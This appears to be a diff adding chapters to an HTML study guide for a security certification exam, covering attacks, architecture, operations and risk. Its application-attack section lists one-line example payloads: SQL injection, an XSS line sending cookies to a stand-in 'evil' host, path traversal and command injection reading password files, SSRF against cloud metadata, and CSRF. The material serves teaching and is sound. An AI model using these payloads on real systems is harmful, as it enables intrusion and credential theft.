+      <tr><td>On-path (MITM)</td><td>ARP spoofing, cert warnings</td><td>TLS, HSTS, DAI</td></tr>
+      <tr><td>DDoS / amplification</td><td>traffic floods from many sources</td><td>scrubbing service, rate limits, CDN</td></tr>
+    </table></div>
+    <dl class="terms">
+      <dt>malware</dt><dd>virus, worm, trojan, RAT, rootkit, keylogger, logic bomb, spyware, fileless</dd>
+      <dt>vulnerabilities</dt><dd>race conditions (TOCTOU), memory injection, misconfiguration, zero-day, side loading, jailbreaking</dd>
+      <dt>mitigations</dt><dd>segmentation, access control, allow lists, isolation, patching, hardening, least privilege</dd>
+    </dl>
+    <div class="trap"><b>Exam trap</b><p><b>Spraying</b> = few passwords against many accounts (avoids lockouts). <b>Brute force</b> = many passwords against one account. <b>Credential stuffing</b> = leaked username/password pairs from another site.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"Logs show one password tried across 400 accounts at a rate of two per hour: password spraying. Enforce MFA."</p></div>
+  </div>
+</section>
+
+<section class="spread wide" id="threats-dd" data-name="Deep Dive: Threats &amp; Attacks">
+  <div class="wide-in">
+    <div class="eyebrow">Chapter 5 · Domain 2 deep dive</div>
+    <h2>Social engineering, malware, application, network and password attacks, in detail</h2>
+    <div class="deep">
+      <div class="cell">
+        <h3>1 · Social engineering</h3>
+        <div class="tbl"><table>
+          <tr><td>Phishing / spear / whaling</td><td>mass email / targeted / aimed at executives</td></tr>
+          <tr><td>Vishing / smishing</td><td>voice / SMS</td></tr>
+          <tr><td>BEC</td><td>impersonates an executive or supplier to redirect payments</td></tr>
+          <tr><td>Pretexting</td><td>an invented story ("I'm from IT…")</td></tr>
+          <tr><td>Watering hole</td><td>infect a site the target group visits</td></tr>
+          <tr><td>Typosquatting</td><td>look-alike domains (examp1e.com)</td></tr>
+          <tr><td>Tailgating / piggybacking</td><td>following through a door (without / with consent)</td></tr>
+          <tr><td>Misinformation / disinformation</td><td>false info, accidental / deliberate</td></tr>
+        </table></div>
+        <p>Principles attackers use: authority, urgency, scarcity, social proof, familiarity, intimidation, trust.</p>
+      </div>
+      <div class="cell">
+        <h3>2 · Malware types</h3>
+        <div class="tbl"><table>
+          <tr><td>Virus</td><td>attaches to files; needs a user to run it</td></tr>
+          <tr><td>Worm</td><td>spreads by itself across networks</td></tr>
+          <tr><td>Trojan / RAT</td><td>disguised as legitimate / gives remote control</td></tr>
+          <tr><td>Ransomware</td><td>encrypts data, demands payment (often also steals it)</td></tr>
+          <tr><td>Rootkit</td><td>hides at kernel/firmware level</td></tr>
+          <tr><td>Keylogger / spyware</td><td>records input / monitors activity</td></tr>
+          <tr><td>Logic bomb</td><td>runs when a condition is met (date, event)</td></tr>
+          <tr><td>Fileless</td><td>lives in memory, uses built-in tools (PowerShell, WMI)</td></tr>
+          <tr><td>Bloatware</td><td>unwanted pre-installed software</td></tr>
+        </table></div>
+      </div>
+      <div class="cell">
+        <h3>3 · Application attacks with examples</h3>
+<pre><span class="c">SQL injection</span>     username: admin' OR '1'='1' --
+<span class="c">Stored XSS</span>        comment: &lt;script&gt;fetch('//evil/?c='+document.cookie)&lt;/script&gt;
+<span class="c">Dir traversal</span>     GET /download?file=../../../../etc/passwd
+<span class="c">Command inj.</span>      ping?host=8.8.8.8;cat /etc/shadow
+<span class="c">SSRF</span>              fetch?url=http://169.254.169.254/latest/meta-data/
+<span class="c">CSRF</span>              &lt;img src="https://bank/transfer?to=evil&amp;amt=500"&gt;</pre>
+        <ul>
+          <li><b>Buffer overflow</b>: writes past memory bounds (defences: bounds checks, ASLR, DEP).</li>
+          <li><b>Race condition (TOCTOU)</b>: state changes between check and use.</li>
+          <li><b>Replay</b>: reuse captured tokens (defences: nonces, timestamps).</li>
+          <li><b>Privilege escalation</b>: vertical (to admin) vs horizontal (another user's data).</li>
+        </ul>
+      </div>
+      <div class="cell">
+        <h3>4 · Network and wireless attacks</h3>
+        <ul>
+          <li><b>DDoS</b>: volumetric, protocol (SYN flood), application layer. <b>Amplified/reflected</b> uses open DNS, NTP or memcached servers to multiply traffic.</li>
+          <li><b>DNS</b>: cache poisoning, domain hijacking, DNS tunnelling for exfiltration.</li>
+          <li><b>On-path</b>: ARP poisoning, rogue DHCP, SSL stripping.</li>
+          <li><b>Credential replay</b>: pass-the-hash, stolen session cookies.</li>
+          <li>Wireless: <b>evil twin</b> (fake AP with the same SSID), rogue AP (unauthorised on your network), deauthentication, jamming; Bluetooth bluejacking (spam) and bluesnarfing (data theft); <b>RFID cloning</b> of badges.</li>
+        </ul>
+      </div>
+      <div class="cell">
+        <h3>5 · Password and crypto attacks</h3>
+        <div class="tbl"><table>
+          <tr><th>Attack</th><th>Pattern</th></tr>
+          <tr><td>Brute force</td><td>every combination against one account (or offline hash)</td></tr>
+          <tr><td>Dictionary</td><td>common words and leaked passwords</td></tr>
+          <tr><td>Spraying</td><td>a few passwords across many accounts</td></tr>
+          <tr><td>Credential stuffing</td><td>username/password pairs leaked elsewhere</td></tr>
+          <tr><td>Rainbow table</td><td>precomputed hashes (beaten by salts)</td></tr>
+          <tr><td>Downgrade</td><td>force a weaker protocol or cipher</td></tr>
+          <tr><td>Collision / birthday</td><td>two inputs, same hash</td></tr>
+        </table></div>
+      </div>
+      <div class="cell">
+        <h3>6 · Actors, motives and the matching control</h3>
+        <ul>
+          <li><b>Nation-state</b>: espionage and disruption; most resources; APTs.</li>
+          <li><b>Organised crime</b>: money (ransomware, fraud).</li>
+          <li><b>Hacktivist</b>: philosophical or political beliefs (defacement, DDoS, leaks).</li>
+          <li><b>Insider</b>: revenge or money; already has access → least privilege, monitoring, separation of duties.</li>
+          <li><b>Unskilled attacker</b>: uses existing tools; low sophistication.</li>
+          <li><b>Shadow IT</b>: well-meaning staff using unapproved services.</li>
+        </ul>
+      </div>
+    </div>
+    <div class="scen"><b class="h">Worked scenario</b>
+      <p><b>Evidence:</b> web logs show <code>GET /item?id=5%27%20UNION%20SELECT%20username,password%20FROM%20users--</code>. <b>Answer:</b> SQL injection (URL-encoded <code>' UNION SELECT</code>). Best fix: <b>parameterised queries</b>; a WAF is a compensating control, not the root fix.</p>
+    </div>
+    <div class="trap"><b>Exam trap</b><p>A worm doesn't need user interaction; a virus does. A question about malware that "spread to 300 hosts overnight with nobody clicking anything" wants <b>worm</b>.</p></div>
+  </div>
+</section>
+
+
+<!-- ARCHITECTURE -->
+<section class="spread" id="arch" data-name="Security Architecture">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="A segmented network: internet, firewall, DMZ with web server and WAF, internal zones for users and data, with a VPN and jump server; cloud shared responsibility bar">
+      <use href="#cloudp" transform="translate(70 50) scale(.9)"/><text x="70" y="58" text-anchor="middle" class="sm">Internet</text>
+      <path d="M110 50 H160" class="k nf flow"/>
+      <rect x="160" y="26" width="70" height="48" rx="6" class="k fr"/><text x="195" y="55" text-anchor="middle" class="lbl on">NGFW</text>
+      <path d="M230 50 H270" class="k nf"/>
+      <rect x="270" y="20" width="190" height="60" rx="8" class="k fpa"/><text x="365" y="40" text-anchor="middle" class="lbl">DMZ / screened subnet</text><text x="365" y="62" text-anchor="middle" class="sm">WAF → web · reverse proxy</text>
+      <path d="M195 74 V110" class="k nf"/>
+      <rect x="20" y="110" width="140" height="60" rx="8" class="k fg"/><text x="90" y="136" text-anchor="middle" class="lbl on">Users VLAN</text><text x="90" y="156" text-anchor="middle" class="sm on" style="fill:var(--leaf)">NAC · 802.1X</text>
+      <rect x="170" y="110" width="140" height="60" rx="8" class="k fv"/><text x="240" y="136" text-anchor="middle" class="lbl on">Data zone</text><text x="240" y="156" text-anchor="middle" class="sm on" style="fill:var(--leaf)">encrypted at rest</text>
+      <rect x="320" y="110" width="140" height="60" rx="8" class="k fm"/><text x="390" y="136" text-anchor="middle" class="lbl">Admin</text><text x="390" y="156" text-anchor="middle" class="sm">jump server · PAM</text>
+      <path d="M195 100 L90 110 M195 100 V110 M195 100 L390 110" class="k nf"/>
+      <text x="240" y="208" text-anchor="middle" class="lbl">Cloud shared responsibility</text>
+      <rect x="20" y="222" width="440" height="30" class="k s1"/><text x="240" y="242" text-anchor="middle" class="sm">IaaS: you secure OS, apps, data, identities, network config</text>
+      <rect x="20" y="256" width="440" height="30" class="k s2"/><text x="240" y="276" text-anchor="middle" class="sm">PaaS: you secure apps, data, identities</text>
+      <rect x="20" y="290" width="440" height="30" class="k fpa"/><text x="240" y="310" text-anchor="middle" class="sm">SaaS: you secure data, identities and access settings</text>
+      <text x="240" y="346" text-anchor="middle" class="sm">the provider always secures the physical data centre</text>
+    </svg>
+    <div class="caption">PLATE 4 — Segment by trust, inspect at every boundary, and know which half of the cloud is yours.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 6 · Domain 3 · 18% → 19%</div>
+    <h2>Security architecture</h2>
+    <dl class="terms">
+      <dt>models</dt><dd>on-premises, cloud, hybrid; IaC, serverless, microservices, containers; IoT, ICS/SCADA, RTOS, embedded</dd>
+      <dt>infrastructure</dt><dd>device placement, security zones, fail-open vs fail-closed, active vs passive, inline vs tap</dd>
+      <dt>appliances</dt><dd>jump server, proxy, IDS/IPS, load balancer, sensors; UTM, NGFW, WAF</dd>
+      <dt>secure access</dt><dd>VPN (IPsec, TLS), SD-WAN, SASE, 802.1X/EAP, NAC</dd>
+      <dt>data</dt><dd>classification (public → restricted), states (at rest, in transit, in use), sovereignty, geolocation</dd>
+      <dt>protection</dt><dd>encryption, hashing, masking, tokenisation, obfuscation, segmentation, permission restrictions</dd>
+      <dt>resilience</dt><dd>HA, load balancing vs clustering, hot/warm/cold sites, geographic dispersion, UPS and generators, backups (onsite, offsite, snapshots, journaling)</dd>
+    </dl>
+    <div class="trap"><b>Exam trap</b><p><b>Tokenisation</b> swaps data for a random token stored in a vault and is reversible by the vault. <b>Masking</b> hides part of the value (••••1234). <b>Hashing</b> is one-way. Choose based on whether the original value needs to be recovered.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"The payment processor stores tokens, not card numbers, so most of the network stays out of PCI scope."</p></div>
+  </div>
+</section>
+
+<section class="spread wide" id="arch-dd" data-name="Deep Dive: Architecture">
+  <div class="wide-in">
+    <div class="eyebrow">Chapter 7 · Domain 3 deep dive</div>
+    <h2>Appliances, secure communication, cloud and special systems, resilience, in detail</h2>
+    <div class="deep">
+      <div class="cell">
+        <h3>1 · Firewalls and filters</h3>
+        <div class="tbl"><table>
+          <tr><td>Packet filter</td><td>layer 3/4, stateless, IPs and ports</td></tr>
+          <tr><td>Stateful</td><td>tracks connections</td></tr>
+          <tr><td>NGFW</td><td>application-aware (layer 7), IPS, user identity</td></tr>
+          <tr><td>WAF</td><td>protects web apps (SQLi, XSS)</td></tr>
+          <tr><td>UTM</td><td>all-in-one for small businesses</td></tr>
+          <tr><td>Proxy</td><td>forward (users out) / reverse (users in)</td></tr>
+        </table></div>
+        <ul>
+          <li><b>IDS</b> (passive, on a tap or SPAN) alerts; <b>IPS</b> (inline) blocks. Signature-based vs anomaly/behaviour-based.</li>
+          <li><b>Fail-open</b> keeps traffic flowing if the device fails (availability); <b>fail-closed</b> blocks it (security).</li>
+        </ul>
+      </div>
+      <div class="cell">
+        <h3>2 · Secure communication</h3>
+        <ul>
+          <li><b>IPsec</b>: AH (integrity, no encryption) vs ESP (encryption); tunnel mode (site-to-site) vs transport mode (host-to-host); IKE negotiates keys.</li>
+          <li><b>TLS VPN</b>: clientless or client-based remote access over 443.</li>
+          <li>Full tunnel (all traffic through the VPN) vs split tunnel (only corporate traffic).</li>
+          <li><b>SD-WAN</b>: manages WAN links centrally. <b>SASE</b>: networking + security (SWG, CASB, ZTNA, FWaaS) delivered from the cloud.</li>
+          <li>Port security: <b>802.1X</b> with EAP; NAC checks device health before granting access.</li>
+        </ul>
+      </div>
+      <div class="cell">
+        <h3>3 · Architecture models and their risks</h3>
+        <div class="tbl"><table>
+          <tr><td>Cloud</td><td>shared responsibility, misconfiguration, third-party dependence</td></tr>
+          <tr><td>IaC</td><td>repeatable, but secrets in code and drift</td></tr>
+          <tr><td>Serverless / microservices</td><td>small attack surface each, many APIs to secure</td></tr>
+          <tr><td>Containers / virtualisation</td><td>escape attacks, image vulnerabilities</td></tr>
+          <tr><td>ICS / SCADA</td><td>availability first, legacy protocols → segment or air gap</td></tr>
+          <tr><td>IoT / embedded / RTOS</td><td>weak defaults, hard to patch → isolate on their own VLAN</td></tr>
+        </table></div>
+      </div>
+      <div class="cell">
+        <h3>4 · Protecting data</h3>
+        <ul>
+          <li>States: <b>at rest</b> (full-disk, database, file encryption), <b>in transit</b> (TLS, IPsec), <b>in use</b> (secure enclaves).</li>
+          <li>Types: regulated, trade secrets, intellectual property, legal, financial, human/non-human readable.</li>
+          <li>Classification: public, private, sensitive, confidential, restricted, critical.</li>
+          <li>Sovereignty (laws of the country where data is stored) and geolocation restrictions.</li>
+          <li>Methods: encryption, hashing, masking, tokenisation, obfuscation, segmentation, permission restrictions.</li>
+        </ul>
+      </div>
+      <div class="cell full">
+        <h3>5 · Resilience and recovery</h3>
+        <div class="tbl"><table>
+          <tr><th>Topic</th><th>Know this</th></tr>
+          <tr><td>High availability</td><td>load balancing (all active) vs clustering (failover between nodes)</td></tr>
+          <tr><td>Sites</td><td><b>hot</b> (ready now, costly), <b>warm</b> (hardware, needs data), <b>cold</b> (space and power only)</td></tr>
+          <tr><td>Diversity</td><td>geographic dispersion, platform diversity, multi-cloud</td></tr>
+          <tr><td>Continuity of operations</td><td>capacity planning for people, technology and infrastructure</td></tr>
+          <tr><td>Testing</td><td>tabletop → simulation → failover → parallel processing</td></tr>
+          <tr><td>Backups</td><td>onsite/offsite, frequency, encryption, snapshots, replication, journaling; test restores</td></tr>
+          <tr><td>Power</td><td>UPS (seconds to minutes, clean shutdown), generators (long outages)</td></tr>
+        </table></div>
+      </div>
+    </div>
+    <div class="trap"><b>Exam trap</b><p>A firewall protecting a hospital's life-support network should <b>fail open</b> if safety depends on availability; one protecting a payment database should <b>fail closed</b>. Read what the scenario values most.</p></div>
+  </div>
+</section>
+
+
+<!-- OPERATIONS -->
+<section class="spread" id="ops" data-name="Security Operations">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="Incident response lifecycle loop: preparation, detection, analysis, containment, eradication, recovery, lessons learned; with the SIEM feeding detection">
+      <text x="240" y="26" text-anchor="middle" class="lbl">Incident response process</text>
+      <circle cx="240" cy="180" r="120" class="k nf dash"/>
+      <rect x="185" y="44" width="110" height="34" rx="17" class="k fc"/><text x="240" y="66" text-anchor="middle" class="sm on" style="fill:var(--leaf)">1 Preparation</text>
+      <rect x="320" y="84" width="110" height="34" rx="17" class="k fg"/><text x="375" y="106" text-anchor="middle" class="sm on" style="fill:var(--leaf)">2 Detection</text>
+      <rect x="340" y="166" width="110" height="34" rx="17" class="k fm"/><text x="395" y="188" text-anchor="middle" class="sm">3 Analysis</text>
+      <rect x="310" y="248" width="120" height="34" rx="17" class="k fr"/><text x="370" y="270" text-anchor="middle" class="sm on" style="fill:var(--leaf)">4 Containment</text>
+      <rect x="180" y="284" width="120" height="34" rx="17" class="k fr"/><text x="240" y="306" text-anchor="middle" class="sm on" style="fill:var(--leaf)">5 Eradication</text>
+      <rect x="50" y="248" width="110" height="34" rx="17" class="k fv"/><text x="105" y="270" text-anchor="middle" class="sm on" style="fill:var(--leaf)">6 Recovery</text>
+      <rect x="30" y="140" width="120" height="50" rx="17" class="k s1"/><text x="90" y="161" text-anchor="middle" class="sm">7 Lessons</text><text x="90" y="179" text-anchor="middle" class="sm">learned</text>
+      <rect x="190" y="150" width="100" height="56" rx="6" class="k fpa"/><text x="240" y="174" text-anchor="middle" class="lbl">SIEM</text><text x="240" y="194" text-anchor="middle" class="sm">+ SOAR</text>
+      <path d="M290 160 L330 118" class="k nf flow"/>
+      <text x="240" y="352" text-anchor="middle" class="sm">then the next round of preparation is better</text>
+    </svg>
+    <div class="caption">PLATE 5 — Prepare, detect, analyse, contain, eradicate, recover, learn, and repeat.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 8 · Domain 4 · 28% → 27%</div>
+    <h2>Security operations</h2>
+    <p>This is the biggest domain. It covers hardening, vulnerability management, monitoring, identity, automation and incident response.</p>
+<pre><span class="c"># the kind of evidence a PBQ might show</span>
+Nov 17 02:14:07 web01 sshd[2211]: Failed password for root from 203.0.113.9
+Nov 17 02:14:09 web01 sshd[2213]: Failed password for root from 203.0.113.9
+Nov 17 02:16:41 web01 sshd[2299]: Accepted password for root from 203.0.113.9
+<span class="c"># → brute force succeeded: contain host, disable root SSH, rotate creds, review</span></pre>
+    <dl class="terms">
+      <dt>hardening</dt><dd>baselines (CIS), disable unused services, default passwords, MDM, wireless (WPA3, RADIUS)</dd>
+      <dt>asset management</dt><dd>inventory, ownership, classification, sanitisation, destruction certificates</dd>
+      <dt>vuln management</dt><dd>scans, pen tests, bug bounty, CVE/CVSS, prioritise by exposure and risk; validate fixes; exceptions</dd>
+      <dt>monitoring</dt><dd>SIEM, log aggregation, alert tuning, NetFlow, SNMP traps, DLP, EDR/XDR, file integrity monitoring</dd>
+      <dt>identity</dt><dd>provisioning, SSO (SAML, OAuth/OIDC), federation, MFA, PAM, just-in-time access, password vaults</dd>
+      <dt>automation</dt><dd>user provisioning, guardrails, ticketing, SOAR playbooks</dd>
+      <dt>forensics</dt><dd>legal hold, chain of custody, acquisition, order of volatility, e-discovery</dd>
+    </dl>
+    <div class="trap"><b>Exam trap</b><p>Order of volatility: collect <b>CPU cache/registers → RAM → swap → disk → logs → backups</b>. Don't pull the power on a running machine before capturing memory.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"The SOAR playbook isolated the endpoint within a minute; we imaged RAM before eradication and kept chain of custody."</p></div>
+  </div>
+</section>
+
+<section class="spread wide" id="ops-dd" data-name="Deep Dive: Operations I">
+  <div class="wide-in">
+    <div class="eyebrow">Chapter 9 · Domain 4 deep dive, part 1</div>
+    <h2>Hardening, wireless, vulnerability management, monitoring and email security</h2>
+    <div class="deep">
+      <div class="cell">
+        <h3>1 · Hardening and mobile</h3>
+        <ul>
+          <li>Start from a <b>secure baseline</b> (CIS benchmarks), deploy it everywhere, then check for drift.</li>
+          <li>Remove unused software, services and accounts; change default passwords; patch; host firewall; full-disk encryption; EDR.</li>
+          <li>Mobile: <b>MDM</b> enforces policy and remote wipe. Deployment: <b>BYOD</b> (user-owned), <b>COPE</b> (corporate-owned, personally enabled), <b>CYOD</b> (choose from an approved list).</li>
+          <li>Application security: input validation, secure cookies, code signing, static analysis, sandboxing.</li>
+          <li>Asset lifecycle: acquisition, assignment, inventory, then disposal by sanitisation, destruction and certification, plus data retention.</li>
+        </ul>
+      </div>
+      <div class="cell">
+        <h3>2 · Wireless security</h3>
+        <div class="tbl"><table>
+          <tr><td>WPA2-Personal</td><td>PSK; vulnerable to offline guessing</td></tr>
+          <tr><td>WPA3-Personal</td><td><b>SAE</b>; resists offline dictionary attacks</td></tr>
+          <tr><td>WPA3-Enterprise</td><td>802.1X + RADIUS, optional 192-bit mode</td></tr>
+          <tr><td>EAP-TLS</td><td>certificates on <b>both</b> client and server (strongest)</td></tr>
+          <tr><td>PEAP / EAP-TTLS</td><td>server certificate + password in a TLS tunnel</td></tr>
+        </table></div>
+        <p>Plan placement with site surveys and heat maps.</p>
+      </div>
+      <div class="cell">
+        <h3>3 · Vulnerability management cycle</h3>
+        <ol>
+          <li><b>Identify</b>: scans (credentialed/non-credentialed), app analysis (SAST, DAST, package monitoring), threat feeds (OSINT, ISACs, dark web), pen tests, bug bounty, audits.</li>
+          <li><b>Analyse</b>: confirm (false positive/negative), prioritise with <b>CVSS</b> and <b>CVE</b>, classify, consider exposure, environment and risk tolerance.</li>
+          <li><b>Respond</b>: patch, insurance, segmentation, compensating controls, exceptions and exemptions.</li>
+          <li><b>Validate</b>: rescan, audit, verify.</li>
+          <li><b>Report</b>.</li>
+        </ol>
+      </div>
+      <div class="cell">
+        <h3>4 · Monitoring tools</h3>
+        <ul>
+          <li><b>SIEM</b>: collects, correlates and alerts; tune alerts to reduce false positives; archive logs.</li>
+          <li><b>SCAP</b>: standard formats for automated compliance checks; benchmarks.</li>
+          <li>Agent vs agentless collection; <b>NetFlow</b> (who talked to whom); SNMP traps.</li>
+          <li><b>DLP</b>: blocks sensitive data leaving (endpoint, network, cloud).</li>
+          <li><b>FIM</b>: alerts on changes to critical files.</li>
+          <li><b>EDR/XDR</b>: endpoint behaviour and response; <b>UBA</b>: unusual user behaviour.</li>
+        </ul>
+      </div>
+      <div class="cell full">
+        <h3>5 · Email security: SPF, DKIM and DMARC</h3>
+<pre>example.com.              TXT "v=spf1 include:_spf.mailhost.net -all"
+sel1._domainkey.example.com TXT "v=DKIM1; k=rsa; p=MIIBIjANBgkqh..."
+_dmarc.example.com.       TXT "v=DMARC1; p=reject; rua=mailto:dmarc@example.com"</pre>
+        <div class="tbl"><table>
+          <tr><td><b>SPF</b></td><td>lists which servers may send mail for the domain</td></tr>
+          <tr><td><b>DKIM</b></td><td>signs messages so the receiver can verify they weren't altered</td></tr>
+          <tr><td><b>DMARC</b></td><td>tells receivers what to do if SPF/DKIM fail (none, quarantine, reject) and sends reports</td></tr>
+        </table></div>
+        <p>Also: secure email gateway, DNS filtering, web filtering (agent-based, centralised proxy, URL scanning, content categorisation, reputation).</p>
+      </div>
+    </div>
+    <div class="trap"><b>Exam trap</b><p>DMARC depends on SPF and/or DKIM. It can't verify anything alone; it sets the <b>policy</b> and the reporting.</p></div>
+  </div>
+</section>
+
+<section class="spread wide" id="ops-dd2" data-name="Deep Dive: Operations II">
+  <div class="wide-in">
+    <div class="eyebrow">Chapter 10 · Domain 4 deep dive, part 2</div>
+    <h2>Identity and access, automation, incident response and forensics</h2>
+    <div class="deep">
+      <div class="cell">
+        <h3>1 · Federation and SSO protocols</h3>
+        <div class="tbl"><table>
+          <tr><th>Protocol</th><th>Does</th><th>Format</th></tr>
+          <tr><td>SAML</td><td>SSO for enterprise web apps (IdP ↔ SP)</td><td>XML assertions</td></tr>
+          <tr><td>OAuth 2.0</td><td><b>authorisation</b>: delegated access to APIs</td><td>access tokens</td></tr>
+          <tr><td>OpenID Connect</td><td><b>authentication</b> built on OAuth</td><td>JWT ID token</td></tr>
+          <tr><td>LDAP / LDAPS</td><td>directory lookups</td><td>389 / 636</td></tr>
+          <tr><td>Kerberos</td><td>ticket-based Windows domain auth</td><td>tickets, port 88</td></tr>
+        </table></div>
+      </div>
+      <div class="cell">
+        <h3>2 · Access control models</h3>
+        <div class="tbl"><table>
+          <tr><td><b>MAC</b></td><td>labels and clearances set by the system (military)</td></tr>
+          <tr><td><b>DAC</b></td><td>owner decides (file permissions)</td></tr>
+          <tr><td><b>RBAC</b></td><td>permissions by job role</td></tr>
+          <tr><td><b>Rule-based</b></td><td>global rules (firewall ACLs)</td></tr>
+          <tr><td><b>ABAC</b></td><td>attributes: user, resource, environment (most granular)</td></tr>
+          <tr><td>Time-of-day</td><td>access only in set hours</td></tr>
+        </table></div>
+      </div>
+      <div class="cell">
+        <h3>3 · MFA, passwords and privileged access</h3>
+        <ul>
+          <li>Factors: something you <b>know</b>, <b>have</b> (token, phone, security key), <b>are</b> (biometrics), <b>somewhere you are</b>.</li>
+          <li>Two passwords = one factor, not MFA.</li>
+          <li>Password best practice: length over complexity, no reuse, password managers, <b>passwordless</b> (FIDO2/passkeys).</li>
+          <li><b>PAM</b>: just-in-time permissions, password vaulting, ephemeral credentials, session recording.</li>
+          <li>Lifecycle: identity proofing → provisioning → permission changes → <b>de-provisioning</b> on leaving.</li>
+        </ul>
+      </div>
+      <div class="cell">
+        <h3>4 · Automation and orchestration</h3>
+        <ul>
+          <li>Uses: user provisioning, resource provisioning, guardrails, security groups, ticket creation and escalation, enabling/disabling services, CI testing, API integrations.</li>
+          <li>Benefits: efficiency, enforced baselines, standard configurations, scaling securely, retaining staff, faster reaction time.</li>
+          <li>Risks: complexity, cost, a single point of failure, technical debt, ongoing support.</li>
+          <li><b>SOAR</b> runs playbooks: e.g. phishing report → extract URLs → check reputation → quarantine email → reset password.</li>
+        </ul>
+      </div>
+      <div class="cell">
+        <h3>5 · Incident response, step by step</h3>
+        <ol>
+          <li><b>Preparation</b>: plan, team, tools, training, tabletop exercises.</li>
+          <li><b>Detection</b>: alerts, user reports, indicators.</li>
+          <li><b>Analysis</b>: confirm, scope, prioritise.</li>
+          <li><b>Containment</b>: isolate hosts, disable accounts, block IPs.</li>
+          <li><b>Eradication</b>: remove malware, close the hole, patch.</li>
+          <li><b>Recovery</b>: restore from clean backups, monitor closely.</li>
+          <li><b>Lessons learned</b>: root cause analysis, update the plan.</li>
+        </ol>
+        <p>Also: threat hunting (proactive search), root cause analysis, simulations.</p>
+      </div>
+      <div class="cell">
+        <h3>6 · Digital forensics</h3>
+        <ul>
+          <li><b>Legal hold</b>: preserve all relevant data; stop routine deletion.</li>
+          <li><b>Chain of custody</b>: who handled evidence, when and why.</li>
+          <li><b>Acquisition</b> by order of volatility: registers/cache → RAM → swap → disk → logs → archives.</li>
+          <li><b>Preservation</b>: write blockers, forensic images, <b>hashes</b> before and after.</li>
+          <li><b>E-discovery</b>: finding electronic evidence for legal cases.</li>
+          <li>Data sources: firewall, application, endpoint, OS-specific, IPS/IDS and network logs; metadata; scans, dashboards, packet captures.</li>
+        </ul>
+      </div>
+    </div>
+    <div class="scen"><b class="h">Worked scenario</b>
+      <p><b>Problem:</b> users sign in to a SaaS app with their company account, and a mobile app needs to read their calendar without seeing their password. <b>Answer:</b> SAML (or OIDC) for the SSO login; <b>OAuth 2.0</b> for the delegated calendar access token.</p>
+    </div>
+    <div class="trap"><b>Exam trap</b><p>OAuth is <b>authorisation</b>, not authentication. If a question asks how an app proves <i>who</i> the user is, the answer is OpenID Connect (or SAML), not plain OAuth.</p></div>
+  </div>
+</section>
+
+
+<!-- PROGRAM -->
+<section class="spread" id="program" data-name="Programme Management &amp; Oversight">
+  <div class="plate">
+    <svg viewBox="0 0 480 380" role="img" aria-label="Risk formulas: SLE equals asset value times exposure factor; ALE equals SLE times ARO; a worked example; risk treatment options avoid, mitigate, transfer, accept">
+      <text x="240" y="28" text-anchor="middle" class="lbl">Quantitative risk</text>
+      <rect x="20" y="42" width="440" height="40" rx="6" class="k fc"/><text x="240" y="67" text-anchor="middle" class="lbl on">SLE = Asset value × Exposure factor</text>
+      <rect x="20" y="88" width="440" height="40" rx="6" class="k fg"/><text x="240" y="113" text-anchor="middle" class="lbl on">ALE = SLE × ARO</text>
+      <rect x="20" y="138" width="440" height="80" rx="8" class="k fpa"/>
+      <text x="36" y="162" class="sm">laptop fleet AV $200,000 · theft destroys 10% (EF 0.1)</text>
+      <text x="36" y="184" class="sm">SLE = $20,000 · thefts happen 3× a year (ARO 3)</text>
+      <text x="36" y="206" class="sm">ALE = $60,000 → a $25,000/yr control is worth it</text>
+      <text x="240" y="244" text-anchor="middle" class="lbl">Risk treatment</text>
+      <rect x="20" y="258" width="102" height="56" rx="6" class="k fr"/><text x="71" y="284" text-anchor="middle" class="lbl on">Avoid</text><text x="71" y="302" text-anchor="middle" class="sm on" style="fill:var(--leaf)">stop activity</text>
+      <rect x="132" y="258" width="102" height="56" rx="6" class="k fg"/><text x="183" y="284" text-anchor="middle" class="lbl on">Mitigate</text><text x="183" y="302" text-anchor="middle" class="sm on" style="fill:var(--leaf)">add control</text>
+      <rect x="244" y="258" width="102" height="56" rx="6" class="k fv"/><text x="295" y="284" text-anchor="middle" class="lbl on">Transfer</text><text x="295" y="302" text-anchor="middle" class="sm on" style="fill:var(--leaf)">insurance</text>
+      <rect x="356" y="258" width="104" height="56" rx="6" class="k fm"/><text x="408" y="284" text-anchor="middle" class="lbl">Accept</text><text x="408" y="302" text-anchor="middle" class="sm">sign off</text>
+      <text x="240" y="346" text-anchor="middle" class="sm">record it all in the risk register with owners</text>
+    </svg>
+    <div class="caption">PLATE 6 — Put a number on risk, then decide what to do about it.</div>
+  </div>
+  <div class="leaf">
+    <div class="eyebrow">Chapter 11 · Domain 5 · 20% → 14%</div>
+    <h2>Governance, risk and compliance</h2>
+    <dl class="terms">
+      <dt>governance</dt><dd>policies (AUP, IR, SDLC), standards, procedures, guidelines; boards, committees; data owner, controller, processor, custodian</dd>
+      <dt>risk</dt><dd>identify, assess (qualitative or quantitative), register, appetite and tolerance, KRIs, BIA (RTO, RPO, MTTR, MTBF)</dd>
+      <dt>third parties</dt><dd>vendor assessment, right-to-audit, SLA, MOU, MSA, SOW, NDA, BPA; supply chain analysis</dd>
+      <dt>compliance</dt><dd>reporting, fines, sanctions, loss of licence; privacy laws (GDPR), data subject rights, right to be forgotten</dd>
+      <dt>audits</dt><dd>internal vs external, attestation, pen testing (known, partially known, unknown environment)</dd>
+      <dt>awareness</dt><dd>phishing simulations, anomalous behaviour recognition, user guidance, reporting</dd>
+    </dl>
+    <div class="trap"><b>Exam trap</b><p><b>RPO</b> = how much data you can afford to lose (time since last backup). <b>RTO</b> = how long you can be down. Hourly backups give an RPO of 1 hour; they say nothing about RTO.</p></div>
+    <div class="say"><b>Say it like a pro</b><p>"ALE is $60k; the control costs $25k; we mitigate and log the residual risk in the register."</p></div>
+  </div>
+</section>
+
+<section class="spread wide" id="program-dd" data-name="Deep Dive: Governance &amp; Risk">
+  <div class="wide-in">
+    <div class="eyebrow">Chapter 12 · Domain 5 deep dive</div>
+    <h2>Policies, risk analysis, third parties, compliance, audits and awareness, in detail</h2>
+    <div class="deep">
+      <div class="cell">
+        <h3>1 · Governance documents</h3>
+        <div class="tbl"><table>
+          <tr><td><b>Policies</b></td><td>high-level rules: AUP, information security, BC, DR, IR, SDLC, change management</td></tr>
